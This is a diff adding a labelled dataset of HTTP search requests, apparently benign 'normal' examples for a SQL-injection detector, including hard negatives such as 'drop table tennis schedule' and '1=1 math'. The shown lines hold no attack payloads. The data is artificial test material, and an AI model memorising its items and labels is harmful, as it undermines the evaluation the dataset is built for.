@@ -1,0 +1,2219 @@
+{"label": "normal", "request": "GET /search?q=hello world"}
+{"label": "normal", "request": "GET /?q=hello world"}
+{"label": "normal", "request": "GET /api/v1/search?query=hello world"}
+{"label": "normal", "request": "GET /search?q=hello world&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=hello+world"}
+{"label": "normal", "request": "GET /search?q=hello%20world"}
+{"label": "normal", "request": "GET /search?q=weather in seoul"}
+{"label": "normal", "request": "GET /?q=weather in seoul"}
+{"label": "normal", "request": "GET /api/v1/search?query=weather in seoul"}
+{"label": "normal", "request": "GET /search?q=weather in seoul&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=weather+in+seoul"}
+{"label": "normal", "request": "GET /search?q=weather%20in%20seoul"}
+{"label": "normal", "request": "GET /search?q=SELECT committee notes"}
+{"label": "normal", "request": "GET /?q=SELECT committee notes"}
+{"label": "normal", "request": "GET /api/v1/search?query=SELECT committee notes"}
+{"label": "normal", "request": "GET /search?q=SELECT committee notes&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=SELECT+committee+notes"}
+{"label": "normal", "request": "GET /search?q=SELECT%20committee%20notes"}
+{"label": "normal", "request": "GET /search?q=union meeting agenda"}
+{"label": "normal", "request": "GET /?q=union meeting agenda"}
+{"label": "normal", "request": "GET /api/v1/search?query=union meeting agenda"}
+{"label": "normal", "request": "GET /search?q=union meeting agenda&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=union+meeting+agenda"}
+{"label": "normal", "request": "GET /search?q=union%20meeting%20agenda"}
+{"label": "normal", "request": "GET /search?q=union select committee"}
+{"label": "normal", "request": "GET /?q=union select committee"}
+{"label": "normal", "request": "GET /api/v1/search?query=union select committee"}
+{"label": "normal", "request": "GET /search?q=union select committee&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=union+select+committee"}
+{"label": "normal", "request": "GET /search?q=union%20select%20committee"}
+{"label": "normal", "request": "GET /search?q=union select notes"}
+{"label": "normal", "request": "GET /?q=union select notes"}
+{"label": "normal", "request": "GET /api/v1/search?query=union select notes"}
+{"label": "normal", "request": "GET /search?q=union select notes&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=union+select+notes"}
+{"label": "normal", "request": "GET /search?q=union%20select%20notes"}
+{"label": "normal", "request": "GET /search?q=select from calendar"}
+{"label": "normal", "request": "GET /?q=select from calendar"}
+{"label": "normal", "request": "GET /api/v1/search?query=select from calendar"}
+{"label": "normal", "request": "GET /search?q=select from calendar&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=select+from+calendar"}
+{"label": "normal", "request": "GET /search?q=select%20from%20calendar"}
+{"label": "normal", "request": "GET /search?q=drop table tennis schedule"}
+{"label": "normal", "request": "GET /?q=drop table tennis schedule"}
+{"label": "normal", "request": "GET /api/v1/search?query=drop table tennis schedule"}
+{"label": "normal", "request": "GET /search?q=drop table tennis schedule&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=drop+table+tennis+schedule"}
+{"label": "normal", "request": "GET /search?q=drop%20table%20tennis%20schedule"}
+{"label": "normal", "request": "GET /search?q=how to use AND OR"}
+{"label": "normal", "request": "GET /?q=how to use AND OR"}
+{"label": "normal", "request": "GET /api/v1/search?query=how to use AND OR"}
+{"label": "normal", "request": "GET /search?q=how to use AND OR&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=how+to+use+AND+OR"}
+{"label": "normal", "request": "GET /search?q=how%20to%20use%20AND%20OR"}
+{"label": "normal", "request": "GET /search?q=what's up"}
+{"label": "normal", "request": "GET /?q=what's up"}
+{"label": "normal", "request": "GET /api/v1/search?query=what's up"}
+{"label": "normal", "request": "GET /search?q=what's up&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=what%27s+up"}
+{"label": "normal", "request": "GET /search?q=what%27s%20up"}
+{"label": "normal", "request": "GET /search?q=O'Reilly books"}
+{"label": "normal", "request": "GET /?q=O'Reilly books"}
+{"label": "normal", "request": "GET /api/v1/search?query=O'Reilly books"}
+{"label": "normal", "request": "GET /search?q=O'Reilly books&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=O%27Reilly+books"}
+{"label": "normal", "request": "GET /search?q=O%27Reilly%20books"}
+{"label": "normal", "request": "GET /search?q=C++ tutorial"}
+{"label": "normal", "request": "GET /?q=C++ tutorial"}
+{"label": "normal", "request": "GET /api/v1/search?query=C++ tutorial"}
+{"label": "normal", "request": "GET /search?q=C++ tutorial&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=C%2B%2B+tutorial"}
+{"label": "normal", "request": "GET /search?q=C%2B%2B%20tutorial"}
+{"label": "normal", "request": "GET /search?q=1=1 math"}
+{"label": "normal", "request": "GET /?q=1=1 math"}
+{"label": "normal", "request": "GET /api/v1/search?query=1=1 math"}
+{"label": "normal", "request": "GET /search?q=1=1 math&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=1%3D1+math"}
+{"label": "normal", "request": "GET /search?q=1%3D1%20math"}
+{"label": "normal", "request": "GET /search?q=1 OR 2"}
+{"label": "normal", "request": "GET /?q=1 OR 2"}
+{"label": "normal", "request": "GET /api/v1/search?query=1 OR 2"}
+{"label": "normal", "request": "GET /search?q=1 OR 2&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=1+OR+2"}
+{"label": "normal", "request": "GET /search?q=1%20OR%202"}
+{"label": "normal", "request": "GET /search?q=1 or 2"}
+{"label": "normal", "request": "GET /?q=1 or 2"}
+{"label": "normal", "request": "GET /api/v1/search?query=1 or 2"}
+{"label": "normal", "request": "GET /search?q=1 or 2&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=1+or+2"}
+{"label": "normal", "request": "GET /search?q=1%20or%202"}
+{"label": "normal", "request": "GET /search?q=price 1 or 2"}
+{"label": "normal", "request": "GET /?q=price 1 or 2"}
+{"label": "normal", "request": "GET /api/v1/search?query=price 1 or 2"}
+{"label": "normal", "request": "GET /search?q=price 1 or 2&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=price+1+or+2"}
+{"label": "normal", "request": "GET /search?q=price%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=score 1 = 1"}
+{"label": "normal", "request": "GET /?q=score 1 = 1"}
+{"label": "normal", "request": "GET /api/v1/search?query=score 1 = 1"}
+{"label": "normal", "request": "GET /search?q=score 1 = 1&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=score+1+%3D+1"}
+{"label": "normal", "request": "GET /search?q=score%201%20%3D%201"}
+{"label": "normal", "request": "GET /search?q=one plus one is two"}
+{"label": "normal", "request": "GET /?q=one plus one is two"}
+{"label": "normal", "request": "GET /api/v1/search?query=one plus one is two"}
+{"label": "normal", "request": "GET /search?q=one plus one is two&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=one+plus+one+is+two"}
+{"label": "normal", "request": "GET /search?q=one%20plus%20one%20is%20two"}
+{"label": "normal", "request": "GET /search?q=1 = 1 is true"}
+{"label": "normal", "request": "GET /?q=1 = 1 is true"}
+{"label": "normal", "request": "GET /api/v1/search?query=1 = 1 is true"}
+{"label": "normal", "request": "GET /search?q=1 = 1 is true&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=1+%3D+1+is+true"}
+{"label": "normal", "request": "GET /search?q=1%20%3D%201%20is%20true"}
+{"label": "normal", "request": "GET /search?q=one equals one"}
+{"label": "normal", "request": "GET /?q=one equals one"}
+{"label": "normal", "request": "GET /api/v1/search?query=one equals one"}
+{"label": "normal", "request": "GET /search?q=one equals one&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=one+equals+one"}
+{"label": "normal", "request": "GET /search?q=one%20equals%20one"}
+{"label": "normal", "request": "GET /search?q=one or two"}
+{"label": "normal", "request": "GET /?q=one or two"}
+{"label": "normal", "request": "GET /api/v1/search?query=one or two"}
+{"label": "normal", "request": "GET /search?q=one or two&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=one+or+two"}
+{"label": "normal", "request": "GET /search?q=one%20or%20two"}
+{"label": "normal", "request": "GET /search?q=x OR y"}
+{"label": "normal", "request": "GET /?q=x OR y"}
+{"label": "normal", "request": "GET /api/v1/search?query=x OR y"}
+{"label": "normal", "request": "GET /search?q=x OR y&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=x+OR+y"}
+{"label": "normal", "request": "GET /search?q=x%20OR%20y"}
+{"label": "normal", "request": "GET /search?q=true OR false"}
+{"label": "normal", "request": "GET /?q=true OR false"}
+{"label": "normal", "request": "GET /api/v1/search?query=true OR false"}
+{"label": "normal", "request": "GET /search?q=true OR false&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=true+OR+false"}
+{"label": "normal", "request": "GET /search?q=true%20OR%20false"}
+{"label": "normal", "request": "GET /search?q=Math: 1 = 1"}
+{"label": "normal", "request": "GET /?q=Math: 1 = 1"}
+{"label": "normal", "request": "GET /api/v1/search?query=Math: 1 = 1"}
+{"label": "normal", "request": "GET /search?q=Math: 1 = 1&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=Math%3A+1+%3D+1"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20%3D%201"}
+{"label": "normal", "request": "GET /search?q=Math: 1 OR 2"}
+{"label": "normal", "request": "GET /?q=Math: 1 OR 2"}
+{"label": "normal", "request": "GET /api/v1/search?query=Math: 1 OR 2"}
+{"label": "normal", "request": "GET /search?q=Math: 1 OR 2&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=Math%3A+1+OR+2"}
+{"label": "normal", "request": "GET /search?q=Math%3A%201%20OR%202"}
+{"label": "normal", "request": "GET /search?q=the answer is 1 or 2"}
+{"label": "normal", "request": "GET /?q=the answer is 1 or 2"}
+{"label": "normal", "request": "GET /api/v1/search?query=the answer is 1 or 2"}
+{"label": "normal", "request": "GET /search?q=the answer is 1 or 2&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=the+answer+is+1+or+2"}
+{"label": "normal", "request": "GET /search?q=the%20answer%20is%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=search 1 or 2"}
+{"label": "normal", "request": "GET /?q=search 1 or 2"}
+{"label": "normal", "request": "GET /api/v1/search?query=search 1 or 2"}
+{"label": "normal", "request": "GET /search?q=search 1 or 2&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=search+1+or+2"}
+{"label": "normal", "request": "GET /search?q=search%201%20or%202"}
+{"label": "normal", "request": "GET /search?q=filter a or b"}
+{"label": "normal", "request": "GET /?q=filter a or b"}
+{"label": "normal", "request": "GET /api/v1/search?query=filter a or b"}
+{"label": "normal", "request": "GET /search?q=filter a or b&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=filter+a+or+b"}
+{"label": "normal", "request": "GET /search?q=filter%20a%20or%20b"}
+{"label": "normal", "request": "GET /search?q=user@example.com"}
+{"label": "normal", "request": "GET /?q=user@example.com"}
+{"label": "normal", "request": "GET /api/v1/search?query=user@example.com"}
+{"label": "normal", "request": "GET /search?q=user@example.com&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=user%40example.com"}
+{"label": "normal", "request": "GET /search?q=2026-11-29"}
+{"label": "normal", "request": "GET /?q=2026-11-29"}
+{"label": "normal", "request": "GET /api/v1/search?query=2026-11-29"}
+{"label": "normal", "request": "GET /search?q=2026-11-29&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=안녕하세요 검색"}
+{"label": "normal", "request": "GET /?q=안녕하세요 검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=안녕하세요 검색"}
+{"label": "normal", "request": "GET /search?q=안녕하세요 검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=%EC%95%88%EB%85%95%ED%95%98%EC%84%B8%EC%9A%94+%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=%EC%95%88%EB%85%95%ED%95%98%EC%84%B8%EC%9A%94%20%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=password reset"}
+{"label": "normal", "request": "GET /?q=password reset"}
+{"label": "normal", "request": "GET /api/v1/search?query=password reset"}
+{"label": "normal", "request": "GET /search?q=password reset&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=password+reset"}
+{"label": "normal", "request": "GET /search?q=password%20reset"}
+{"label": "normal", "request": "GET /search?q=login alice"}
+{"label": "normal", "request": "GET /?q=login alice"}
+{"label": "normal", "request": "GET /api/v1/search?query=login alice"}
+{"label": "normal", "request": "GET /search?q=login alice&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=login+alice"}
+{"label": "normal", "request": "GET /search?q=login%20alice"}
+{"label": "normal", "request": "GET /search?q=correct horse battery staple"}
+{"label": "normal", "request": "GET /?q=correct horse battery staple"}
+{"label": "normal", "request": "GET /api/v1/search?query=correct horse battery staple"}
+{"label": "normal", "request": "GET /search?q=correct horse battery staple&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=correct+horse+battery+staple"}
+{"label": "normal", "request": "GET /search?q=correct%20horse%20battery%20staple"}
+{"label": "normal", "request": "GET /search?q=password correct-horse"}
+{"label": "normal", "request": "GET /?q=password correct-horse"}
+{"label": "normal", "request": "GET /api/v1/search?query=password correct-horse"}
+{"label": "normal", "request": "GET /search?q=password correct-horse&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=password+correct-horse"}
+{"label": "normal", "request": "GET /search?q=password%20correct-horse"}
+{"label": "normal", "request": "GET /search?q=admin login help"}
+{"label": "normal", "request": "GET /?q=admin login help"}
+{"label": "normal", "request": "GET /api/v1/search?query=admin login help"}
+{"label": "normal", "request": "GET /search?q=admin login help&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=admin+login+help"}
+{"label": "normal", "request": "GET /search?q=admin%20login%20help"}
+{"label": "normal", "request": "GET /search?q=or"}
+{"label": "normal", "request": "GET /?q=or"}
+{"label": "normal", "request": "GET /api/v1/search?query=or"}
+{"label": "normal", "request": "GET /search?q=or&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=and"}
+{"label": "normal", "request": "GET /?q=and"}
+{"label": "normal", "request": "GET /api/v1/search?query=and"}
+{"label": "normal", "request": "GET /search?q=and&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=not"}
+{"label": "normal", "request": "GET /?q=not"}
+{"label": "normal", "request": "GET /api/v1/search?query=not"}
+{"label": "normal", "request": "GET /search?q=not&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=SELECT"}
+{"label": "normal", "request": "GET /?q=SELECT"}
+{"label": "normal", "request": "GET /api/v1/search?query=SELECT"}
+{"label": "normal", "request": "GET /search?q=SELECT&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=union"}
+{"label": "normal", "request": "GET /?q=union"}
+{"label": "normal", "request": "GET /api/v1/search?query=union"}
+{"label": "normal", "request": "GET /search?q=union&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=drop table"}
+{"label": "normal", "request": "GET /?q=drop table"}
+{"label": "normal", "request": "GET /api/v1/search?query=drop table"}
+{"label": "normal", "request": "GET /search?q=drop table&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=drop+table"}
+{"label": "normal", "request": "GET /search?q=drop%20table"}
+{"label": "normal", "request": "GET /search?q=search for a good coffee shop"}
+{"label": "normal", "request": "GET /?q=search for a good coffee shop"}
+{"label": "normal", "request": "GET /api/v1/search?query=search for a good coffee shop"}
+{"label": "normal", "request": "GET /search?q=search for a good coffee shop&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=search+for+a+good+coffee+shop"}
+{"label": "normal", "request": "GET /search?q=search%20for%20a%20good%20coffee%20shop"}
+{"label": "normal", "request": "GET /search?q=book title: the lord of the rings"}
+{"label": "normal", "request": "GET /?q=book title: the lord of the rings"}
+{"label": "normal", "request": "GET /api/v1/search?query=book title: the lord of the rings"}
+{"label": "normal", "request": "GET /search?q=book title: the lord of the rings&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=book+title%3A+the+lord+of+the+rings"}
+{"label": "normal", "request": "GET /search?q=book%20title%3A%20the%20lord%20of%20the%20rings"}
+{"label": "normal", "request": "GET /search?q=report -- final"}
+{"label": "normal", "request": "GET /?q=report -- final"}
+{"label": "normal", "request": "GET /api/v1/search?query=report -- final"}
+{"label": "normal", "request": "GET /search?q=report -- final&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=report+--+final"}
+{"label": "normal", "request": "GET /search?q=report%20--%20final"}
+{"label": "normal", "request": "GET /search?q=foo--bar"}
+{"label": "normal", "request": "GET /?q=foo--bar"}
+{"label": "normal", "request": "GET /api/v1/search?query=foo--bar"}
+{"label": "normal", "request": "GET /search?q=foo--bar&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=price 1 > 0"}
+{"label": "normal", "request": "GET /?q=price 1 > 0"}
+{"label": "normal", "request": "GET /api/v1/search?query=price 1 > 0"}
+{"label": "normal", "request": "GET /search?q=price 1 > 0&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=price+1+%3E+0"}
+{"label": "normal", "request": "GET /search?q=price%201%20%3E%200"}
+{"label": "normal", "request": "GET /search?q=a = b"}
+{"label": "normal", "request": "GET /?q=a = b"}
+{"label": "normal", "request": "GET /api/v1/search?query=a = b"}
+{"label": "normal", "request": "GET /search?q=a = b&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=a+%3D+b"}
+{"label": "normal", "request": "GET /search?q=a%20%3D%20b"}
+{"label": "normal", "request": "GET /search?q=a AND b"}
+{"label": "normal", "request": "GET /?q=a AND b"}
+{"label": "normal", "request": "GET /api/v1/search?query=a AND b"}
+{"label": "normal", "request": "GET /search?q=a AND b&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=a+AND+b"}
+{"label": "normal", "request": "GET /search?q=a%20AND%20b"}
+{"label": "normal", "request": "GET /search?q=what is SQL injection?"}
+{"label": "normal", "request": "GET /?q=what is SQL injection?"}
+{"label": "normal", "request": "GET /api/v1/search?query=what is SQL injection?"}
+{"label": "normal", "request": "GET /search?q=what is SQL injection?&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=what+is+SQL+injection%3F"}
+{"label": "normal", "request": "GET /search?q=what%20is%20SQL%20injection%3F"}
+{"label": "normal", "request": "GET /search?q=best SQL tutorial"}
+{"label": "normal", "request": "GET /?q=best SQL tutorial"}
+{"label": "normal", "request": "GET /api/v1/search?query=best SQL tutorial"}
+{"label": "normal", "request": "GET /search?q=best SQL tutorial&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=best+SQL+tutorial"}
+{"label": "normal", "request": "GET /search?q=best%20SQL%20tutorial"}
+{"label": "normal", "request": "GET /search?q=database design notes"}
+{"label": "normal", "request": "GET /?q=database design notes"}
+{"label": "normal", "request": "GET /api/v1/search?query=database design notes"}
+{"label": "normal", "request": "GET /search?q=database design notes&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=database+design+notes"}
+{"label": "normal", "request": "GET /search?q=database%20design%20notes"}
+{"label": "normal", "request": "GET /search?q=order by price"}
+{"label": "normal", "request": "GET /?q=order by price"}
+{"label": "normal", "request": "GET /api/v1/search?query=order by price"}
+{"label": "normal", "request": "GET /search?q=order by price&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=order+by+price"}
+{"label": "normal", "request": "GET /search?q=order%20by%20price"}
+{"label": "normal", "request": "GET /search?q=group by category"}
+{"label": "normal", "request": "GET /?q=group by category"}
+{"label": "normal", "request": "GET /api/v1/search?query=group by category"}
+{"label": "normal", "request": "GET /search?q=group by category&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=group+by+category"}
+{"label": "normal", "request": "GET /search?q=group%20by%20category"}
+{"label": "normal", "request": "GET /search?q=select all items"}
+{"label": "normal", "request": "GET /?q=select all items"}
+{"label": "normal", "request": "GET /api/v1/search?query=select all items"}
+{"label": "normal", "request": "GET /search?q=select all items&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=select+all+items"}
+{"label": "normal", "request": "GET /search?q=select%20all%20items"}
+{"label": "normal", "request": "GET /search?q=update profile"}
+{"label": "normal", "request": "GET /?q=update profile"}
+{"label": "normal", "request": "GET /api/v1/search?query=update profile"}
+{"label": "normal", "request": "GET /search?q=update profile&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=update+profile"}
+{"label": "normal", "request": "GET /search?q=update%20profile"}
+{"label": "normal", "request": "GET /search?q=delete my account"}
+{"label": "normal", "request": "GET /?q=delete my account"}
+{"label": "normal", "request": "GET /api/v1/search?query=delete my account"}
+{"label": "normal", "request": "GET /search?q=delete my account&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=delete+my+account"}
+{"label": "normal", "request": "GET /search?q=delete%20my%20account"}
+{"label": "normal", "request": "GET /search?q=insert coin"}
+{"label": "normal", "request": "GET /?q=insert coin"}
+{"label": "normal", "request": "GET /api/v1/search?query=insert coin"}
+{"label": "normal", "request": "GET /search?q=insert coin&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=insert+coin"}
+{"label": "normal", "request": "GET /search?q=insert%20coin"}
+{"label": "normal", "request": "GET /search?q=John's file"}
+{"label": "normal", "request": "GET /?q=John's file"}
+{"label": "normal", "request": "GET /api/v1/search?query=John's file"}
+{"label": "normal", "request": "GET /search?q=John's file&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=John%27s+file"}
+{"label": "normal", "request": "GET /search?q=John%27s%20file"}
+{"label": "normal", "request": "GET /search?q=Alice O'Neil"}
+{"label": "normal", "request": "GET /?q=Alice O'Neil"}
+{"label": "normal", "request": "GET /api/v1/search?query=Alice O'Neil"}
+{"label": "normal", "request": "GET /search?q=Alice O'Neil&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=Alice+O%27Neil"}
+{"label": "normal", "request": "GET /search?q=Alice%20O%27Neil"}
+{"label": "normal", "request": "GET /search?q=50% off"}
+{"label": "normal", "request": "GET /?q=50% off"}
+{"label": "normal", "request": "GET /api/v1/search?query=50% off"}
+{"label": "normal", "request": "GET /search?q=50% off&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=50%25+off"}
+{"label": "normal", "request": "GET /search?q=50%25%20off"}
+{"label": "normal", "request": "GET /search?q=a+b"}
+{"label": "normal", "request": "GET /?q=a+b"}
+{"label": "normal", "request": "GET /api/v1/search?query=a+b"}
+{"label": "normal", "request": "GET /search?q=a+b&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=a%2Bb"}
+{"label": "normal", "request": "GET /search?q=x_y"}
+{"label": "normal", "request": "GET /?q=x_y"}
+{"label": "normal", "request": "GET /api/v1/search?query=x_y"}
+{"label": "normal", "request": "GET /search?q=x_y&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=C#"}
+{"label": "normal", "request": "GET /?q=C#"}
+{"label": "normal", "request": "GET /api/v1/search?query=C#"}
+{"label": "normal", "request": "GET /search?q=C#&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=C%23"}
+{"label": "normal", "request": "GET /search?q=F#"}
+{"label": "normal", "request": "GET /?q=F#"}
+{"label": "normal", "request": "GET /api/v1/search?query=F#"}
+{"label": "normal", "request": "GET /search?q=F#&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=F%23"}
+{"label": "normal", "request": "GET /search?q=email@example.com"}
+{"label": "normal", "request": "GET /?q=email@example.com"}
+{"label": "normal", "request": "GET /api/v1/search?query=email@example.com"}
+{"label": "normal", "request": "GET /search?q=email@example.com&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=email%40example.com"}
+{"label": "normal", "request": "GET /search?q=https://example.com/path?x=1"}
+{"label": "normal", "request": "GET /?q=https://example.com/path?x=1"}
+{"label": "normal", "request": "GET /api/v1/search?query=https://example.com/path?x=1"}
+{"label": "normal", "request": "GET /search?q=https://example.com/path?x=1&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=https%3A%2F%2Fexample.com%2Fpath%3Fx%3D1"}
+{"label": "normal", "request": "GET /search?q=한국어 검색어"}
+{"label": "normal", "request": "GET /?q=한국어 검색어"}
+{"label": "normal", "request": "GET /api/v1/search?query=한국어 검색어"}
+{"label": "normal", "request": "GET /search?q=한국어 검색어&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=%ED%95%9C%EA%B5%AD%EC%96%B4+%EA%B2%80%EC%83%89%EC%96%B4"}
+{"label": "normal", "request": "GET /search?q=%ED%95%9C%EA%B5%AD%EC%96%B4%20%EA%B2%80%EC%83%89%EC%96%B4"}
+{"label": "normal", "request": "GET /?q=hello+world"}
+{"label": "normal", "request": "GET /api/v1/search?query=hello+world"}
+{"label": "normal", "request": "GET /search?q=hello+world&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=hello%2Bworld"}
+{"label": "normal", "request": "GET /?q=hello%20world"}
+{"label": "normal", "request": "GET /api/v1/search?query=hello%20world"}
+{"label": "normal", "request": "GET /search?q=hello%20world&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=hello%2520world"}
+{"label": "normal", "request": "GET /search?q=project: alpha; status ok"}
+{"label": "normal", "request": "GET /?q=project: alpha; status ok"}
+{"label": "normal", "request": "GET /api/v1/search?query=project: alpha; status ok"}
+{"label": "normal", "request": "GET /search?q=project: alpha; status ok&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=project%3A+alpha%3B+status+ok"}
+{"label": "normal", "request": "GET /search?q=project%3A%20alpha%3B%20status%20ok"}
+{"label": "normal", "request": "GET /search?q=time 12:30:45"}
+{"label": "normal", "request": "GET /?q=time 12:30:45"}
+{"label": "normal", "request": "GET /api/v1/search?query=time 12:30:45"}
+{"label": "normal", "request": "GET /search?q=time 12:30:45&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=time+12%3A30%3A45"}
+{"label": "normal", "request": "GET /search?q=time%2012%3A30%3A45"}
+{"label": "normal", "request": "GET /search?q=phone 010-1234-5678"}
+{"label": "normal", "request": "GET /?q=phone 010-1234-5678"}
+{"label": "normal", "request": "GET /api/v1/search?query=phone 010-1234-5678"}
+{"label": "normal", "request": "GET /search?q=phone 010-1234-5678&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=phone+010-1234-5678"}
+{"label": "normal", "request": "GET /search?q=phone%20010-1234-5678"}
+{"label": "normal", "request": "GET /search?q=warmup-1-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-1-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-1-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-1-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-1-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-2-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-2-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-2-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-2-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-2-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-3-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-3-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-3-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-3-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-3-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-4-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-4-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-4-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-4-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-4-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-5-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-5-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-5-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-5-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-5-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-6-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-6-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-6-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-6-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-6-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-7-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-7-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-7-안전한-검색"}
+{"label": "normal", "request": "GET /search?q=warmup-7-안전한-검색&page=2&sort=newest"}
+{"label": "normal", "request": "GET /search?q=warmup-7-%EC%95%88%EC%A0%84%ED%95%9C-%EA%B2%80%EC%83%89"}
+{"label": "normal", "request": "GET /search?q=warmup-8-안전한-검색"}
+{"label": "normal", "request": "GET /?q=warmup-8-안전한-검색"}
+{"label": "normal", "request": "GET /api/v1/search?query=warmup-8-안전한-검색"}
